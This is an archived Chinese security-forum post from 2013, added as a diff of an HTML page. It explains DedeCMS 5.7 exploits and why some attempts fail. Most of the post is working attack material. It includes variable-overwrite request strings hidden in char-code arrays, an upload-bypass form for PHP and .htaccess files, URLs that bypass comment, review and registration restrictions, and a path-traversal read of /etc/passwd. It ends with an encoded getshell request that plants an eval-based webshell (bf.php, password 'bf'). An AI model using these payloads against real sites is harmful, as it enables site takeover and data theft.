@@ -1,0 +1,191 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>我来说说最新这个dedecms getshell 不成功的原因吧</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>我来说说最新这个dedecms getshell 不成功的原因吧</h1>
+
+<div class="meta">
+
+作者：冰封
+
+<br>
+
+发布时间：2013-06-08 12:09:48
+
+<br>
+
+浏览：12355
+
+&nbsp;&nbsp;
+
+评论：71
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">我来说说最新这个dedecms getshell 不成功的原因吧</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-06-08 12:09:48</span>
+<span class="meta_comments"><a href="articles-23086.html#comments">71</a></span>
+                        <span class="meta_author"><a href="members-profile-5770.html" title="冰封" rel="author" class="article-meta-data"><i class="fa fa-user"></i>冰封</a></span>
+                        <span class="meta_eyes">12355</span>
+                        <span class="meta_thumbs_up">7</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">如题直接给代码<br>
+data/config.cache.inc.php<div id="code0"><pre><code class="php">$cfg_mysql_type = 'mysql';</code></pre></div>include/common.inc.php<div id="code1"><pre><code class="php">//引入数据库类<br>
+if ($GLOBALS['cfg_mysql_type'] == 'mysqli' &amp;&amp; function_exists("mysqli_init")) //如果配置的是 mysql 或者 mysqli_init() 支持这个函数 都是可以成功的<br>
+{<br>
+&nbsp; &nbsp; require_once(DEDEINC.'/dedesqli.class.php');<br>
+} else {<br>
+&nbsp; &nbsp; require_once(DEDEINC.'/dedesql.class.php'); //漏洞文件出在这里 具体不分析了<br>
+}</code></pre></div>写个主要是看到很多人唧唧歪歪 的说什么不行 骗子什么的 不懂表乱说 多看几行代码！ <br>
+多说一句 只对dede5.7 有效 dede5.6 因为官方重新封装了chr 函数<br>
+ 但是 在调用这个chr 函数的时候没有成功 会爆路径<br>
+<br>
+虽然自己在很早前也发现了这个漏洞 但是 既然漏洞已经公布 我也马后炮一下吧 自己当成写了几个exp 但是没有前一位基友写的好<br>
+$cfg_mb_addontype = 'swf|mpg|mp3|rm|rmvb|wmv|wma|wav|mid|mov|zip|rar|doc|xsl|ppt|wps';<br>
+覆盖 $cfg_mb_addontype 的上传漏洞<div id="code2"><pre><code class="xhtml">&lt;form name="form1" action="http://loalhost/member/uploads_add.php?arrs1[]=99&amp;arrs1[]=102&amp;arrs1[]=103&amp;arrs1[]=95&amp;arrs1[]=109&amp;arrs1[]=98&amp;arrs1[]=95&amp;arrs1[]=97&amp;arrs1[]=100&amp;arrs1[]=100&amp;arrs1[]=111&amp;arrs1[]=110&amp;arrs1[]=116&amp;arrs1[]=121&amp;arrs1[]=112&amp;arrs1[]=101&amp;arrs2[]=124&amp;arrs2[]=46&amp;arrs2[]=104&amp;arrs2[]=116&amp;arrs2[]=97&amp;arrs2[]=99&amp;arrs2[]=99&amp;arrs2[]=101&amp;arrs2[]=115&amp;arrs2[]=115&amp;arrs2[]=13&amp;arrs2[]=10&amp;arrs2[]=124&amp;arrs2[]=97&amp;arrs2[]=115&amp;arrs2[]=97&amp;arrs2[]=124&amp;arrs2[]=99&amp;arrs2[]=100&amp;arrs2[]=120&amp;arrs2[]=124&amp;arrs2[]=99&amp;arrs2[]=101&amp;arrs2[]=114&amp;arrs2[]=124&amp;arrs2[]=97&amp;arrs2[]=115&amp;arrs2[]=104&amp;arrs2[]=120&amp;arrs2[]=124&amp;arrs2[]=112&amp;arrs2[]=104&amp;arrs2[]=116&amp;arrs2[]=109&amp;arrs2[]=108&amp;arrs2[]=124&amp;arrs2[]=80&amp;arrs2[]=32&amp;arrs2[]=104&amp;arrs2[]=112&amp;arrs2[]=124&amp;arrs2[]=80&amp;arrs2[]=32&amp;arrs2[]=72&amp;arrs2[]=80&amp;arrs2[]=124&amp;arrs2[]=80&amp;arrs2[]=104&amp;arrs2[]=112&amp;arrs2[]=124&amp;arrs2[]=112&amp;arrs2[]=104&amp;arrs2[]=112&amp;arrs2[]=124" method="post" enctype="multipart/form-data" &gt;<br>
+&nbsp;&nbsp;&lt;input type="hidden" name="mediatype" value="4" /&gt;<br>
+&nbsp;&nbsp;&lt;input type="hidden" name="dopost" value="save" /&gt; <br>
+&nbsp;&nbsp;&lt;input name="addonfile" type="file" id="addonfile" /&gt;<br>
+&nbsp;&nbsp;&lt;button class="button2" type="submit" &gt;提交&lt;/button&gt;&lt;br&gt;<br>
+1,必须登陆用户。&lt;br&gt;<br>
+2,将待上传PHP文件扩展名改为“P hp”。即可上传Php&lt;br&gt;<br>
+3,其他|.htaccess |asa|cdx|cer|ashx|phtml直接上传&lt;br&gt;<br>
+&lt;/form&gt;</code></pre></div>还记得我上次发的 feedback.php 文件 2次注入么？ 虽然我当初没有绕过60个字节 但是还有xss 嘛<br>
+但是很多基友说 评论关闭了 不允许游客 发表 很鸡肋 ---------- 真的很鸡肋么<br>
+系统已经禁止评论功能！<br>
+<br>
+&amp;arrs1[]=99&amp;arrs1[]=102&amp;arrs1[]=103&amp;arrs1[]=95&amp;arrs1[]=102&amp;arrs1[]=101&amp;arrs1[]=101&amp;arrs1[]=100&amp;arrs1[]=98&amp;arrs1[]=97&amp;arrs1[]=99&amp;arrs1[]=107&amp;arrs1[]=95&amp;arrs1[]=102&amp;arrs1[]=111&amp;arrs1[]=114&amp;arrs1[]=98&amp;arrs1[]=105&amp;arrs1[]=100&amp;arrs2[]=99<br>
+<br>
+绕过游客禁止评论<br>
+<br>
+&amp;arrs1[]=99&amp;arrs1[]=102&amp;arrs1[]=103&amp;arrs1[]=95&amp;arrs1[]=102&amp;arrs1[]=101&amp;arrs1[]=101&amp;arrs1[]=100&amp;arrs1[]=98&amp;arrs1[]=97&amp;arrs1[]=99&amp;arrs1[]=107&amp;arrs1[]=95&amp;arrs1[]=103&amp;arrs1[]=117&amp;arrs1[]=101&amp;arrs1[]=115&amp;arrs1[]=116&amp;arrs2[]=99<br>
+<br>
+还有要审核后才能看&nbsp;&nbsp;办法总是有的<br>
+过审核：<br>
+<br>
+feedback.php?aid=609&amp;arrs1[]=99&amp;arrs1[]=102&amp;arrs1[]=103&amp;arrs1[]=95&amp;arrs1[]=102&amp;arrs1[]=101&amp;arrs1[]=101&amp;arrs1[]=100&amp;arrs1[]=98&amp;arrs1[]=97&amp;arrs1[]=99&amp;arrs1[]=107&amp;arrs1[]=99&amp;arrs1[]=104&amp;arrs1[]=101&amp;arrs1[]=99&amp;arrs1[]=107&amp;arrs2[]=99<br>
+<br>
+上次有基友发布了一个dede 包含漏洞<br>
+又很多人说关闭了会员很鸡肋<br>
+我就不说 绕过会员关闭<br>
+/plus/carbuyaction.php?dopost=return&amp;code=../../../../../../../../../etc/passwd%00&amp;arrs1[]=99&amp;arrs1[]=102&amp;arrs1[]=103&amp;arrs1[]=95&amp;arrs1[]=109&amp;arrs1[]=98&amp;arrs1[]=95&amp;arrs1[]=111&amp;arrs1[]=112&amp;arrs1[]=101&amp;arrs1[]=110&amp;arrs1[]=99&amp;_REQUEST[code]=alipay<br>
+<br>
+ 再来一发 会员开启 禁止注册绕过<br>
+<br>
+member/index_do.php?fmdo=user&amp;dopost=regnew&amp;arrs1[]=99&amp;arrs1[]=102&amp;arrs1[]=103&amp;arrs1[]=95&amp;arrs1[]=109&amp;arrs1[]=98&amp;arrs1[]=95&amp;arrs1[]=97&amp;arrs1[]=108&amp;arrs1[]=108&amp;arrs1[]=111,&amp;arrs1[]=119&amp;arrs1[]=114&amp;arrs1[]=101&amp;arrs1[]=103&amp;arrs2[]=99<br>
+<br>
+汗珍藏了快一年的0day 就这样消失了<br>
+<br>
+给最新getshell exp <br>
+<br>
+这个是 imspider 给出的方法 很赞 是update 的方法 有点缺陷 听说有大牛找了insert 的方法&nbsp;&nbsp;想要的自己去找吧<br>
+http://localhost/uploads/plus/download.php?open=1&amp;arrs1[]=99&amp;arrs1[]=102&amp;arrs1[]=103&amp;arrs1[]=95&amp;arrs1[]=100&amp;arrs1[]=98&amp;arrs1[]=112&amp;arrs1[]=114&amp;arrs1[]=101&amp;arrs1[]=102&amp;arrs1[]=105&amp;arrs1[]=120&amp;arrs2[]=109&amp;arrs2[]=121&amp;arrs2[]=116&amp;arrs2[]=97&amp;arrs2[]=103&amp;arrs2[]=96&amp;arrs2[]=32&amp;arrs2[]=83&amp;arrs2[]=69&amp;arrs2[]=84&amp;arrs2[]=32&amp;arrs2[]=96&amp;arrs2[]=110&amp;arrs2[]=111&amp;arrs2[]=114&amp;arrs2[]=109&amp;arrs2[]=98&amp;arrs2[]=111&amp;arrs2[]=100&amp;arrs2[]=121&amp;arrs2[]=96&amp;arrs2[]=32&amp;arrs2[]=61&amp;arrs2[]=32&amp;arrs2[]=39&amp;arrs2[]=123&amp;arrs2[]=100&amp;arrs2[]=101&amp;arrs2[]=100&amp;arrs2[]=101&amp;arrs2[]=58&amp;arrs2[]=112&amp;arrs2[]=104&amp;arrs2[]=112&amp;arrs2[]=125&amp;arrs2[]=36&amp;arrs2[]=102&amp;arrs2[]=112&amp;arrs2[]=32&amp;arrs2[]=61&amp;arrs2[]=32&amp;arrs2[]=64&amp;arrs2[]=102&amp;arrs2[]=111&amp;arrs2[]=112&amp;arrs2[]=101&amp;arrs2[]=110&amp;arrs2[]=40&amp;arrs2[]=34&amp;arrs2[]=98&amp;arrs2[]=102&amp;arrs2[]=46&amp;arrs2[]=112&amp;arrs2[]=104&amp;arrs2[]=112&amp;arrs2[]=34&amp;arrs2[]=44&amp;arrs2[]=32&amp;arrs2[]=92&amp;arrs2[]=39&amp;arrs2[]=97&amp;arrs2[]=92&amp;arrs2[]=39&amp;arrs2[]=41&amp;arrs2[]=59&amp;arrs2[]=64&amp;arrs2[]=102&amp;arrs2[]=119&amp;arrs2[]=114&amp;arrs2[]=105&amp;arrs2[]=116&amp;arrs2[]=101&amp;arrs2[]=40&amp;arrs2[]=36&amp;arrs2[]=102&amp;arrs2[]=112&amp;arrs2[]=44&amp;arrs2[]=32&amp;arrs2[]=92&amp;arrs2[]=39&amp;arrs2[]=60&amp;arrs2[]=63&amp;arrs2[]=112&amp;arrs2[]=104&amp;arrs2[]=112&amp;arrs2[]=32&amp;arrs2[]=64&amp;arrs2[]=101&amp;arrs2[]=118&amp;arrs2[]=97&amp;arrs2[]=108&amp;arrs2[]=40&amp;arrs2[]=36&amp;arrs2[]=95&amp;arrs2[]=80&amp;arrs2[]=79&amp;arrs2[]=83&amp;arrs2[]=84&amp;arrs2[]=91&amp;arrs2[]=98&amp;arrs2[]=102&amp;arrs2[]=93&amp;arrs2[]=41&amp;arrs2[]=32&amp;arrs2[]=63&amp;arrs2[]=62&amp;arrs2[]=92&amp;arrs2[]=39&amp;arrs2[]=41&amp;arrs2[]=59&amp;arrs2[]=101&amp;arrs2[]=99&amp;arrs2[]=104&amp;arrs2[]=111&amp;arrs2[]=32&amp;arrs2[]=34&amp;arrs2[]=79&amp;arrs2[]=75&amp;arrs2[]=34&amp;arrs2[]=59&amp;arrs2[]=64&amp;arrs2[]=102&amp;arrs2[]=99&amp;arrs2[]=108&amp;arrs2[]=111&amp;arrs2[]=115&amp;arrs2[]=101&amp;arrs2[]=40&amp;arrs2[]=36&amp;arrs2[]=102&amp;arrs2[]=112&amp;arrs2[]=41&amp;arrs2[]=59&amp;arrs2[]=123&amp;arrs2[]=47&amp;arrs2[]=100&amp;arrs2[]=101&amp;arrs2[]=100&amp;arrs2[]=101&amp;arrs2[]=58&amp;arrs2[]=112&amp;arrs2[]=104&amp;arrs2[]=112&amp;arrs2[]=125&amp;arrs2[]=39&amp;arrs2[]=32&amp;arrs2[]=87&amp;arrs2[]=72&amp;arrs2[]=69&amp;arrs2[]=82&amp;arrs2[]=69&amp;arrs2[]=32&amp;arrs2[]=96&amp;arrs2[]=97&amp;arrs2[]=105&amp;arrs2[]=100&amp;arrs2[]=96&amp;arrs2[]=32&amp;arrs2[]=61&amp;arrs2[]=49&amp;arrs2[]=35<br>
+<br>
+http://localhost/uploads/plus/mytag_js.php?aid=1 <br>
+看源代码 如果返回 ok 就表示 成功 <br>
+http://localhost/uploads/plus/bf.php 密码 bf<br>
+<br>
+<br>
+找后台？ 又这个必要么？？？？？？？？？？？</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/57/70_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5770.html"><span>冰封</span></a><span class="posts">35篇文章</span><span class="posts">787篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
